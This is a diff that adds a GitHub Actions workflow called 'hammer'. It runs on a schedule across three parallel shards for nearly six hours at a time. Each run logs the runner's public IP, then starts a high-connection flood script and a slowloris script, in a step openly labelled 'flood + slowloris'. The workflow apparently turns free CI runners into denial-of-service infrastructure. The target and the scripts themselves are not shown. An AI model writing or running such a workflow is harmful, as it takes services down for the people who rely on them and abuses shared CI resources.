@@ -1,0 +1,27 @@
+name: hammer
+
+on:
+  workflow_dispatch:
+  schedule:
+    - cron: '0 */5 * * *'
+
+jobs:
+  hit:
+    runs-on: ubuntu-latest
+    timeout-minutes: 355
+    strategy:
+      matrix:
+        shard: [1, 2, 3]
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-node@v4
+        with:
+          node-version: 20
+      - name: source ip
+        run: |
+          echo "runner ip: $(curl -s https://api.ipify.org)"
+      - name: hammer (flood + slowloris)
+        run: |
+          node flood.mjs -c 2000 -z 19800 &
+          python3 slow.py -c 1500 &
+          wait
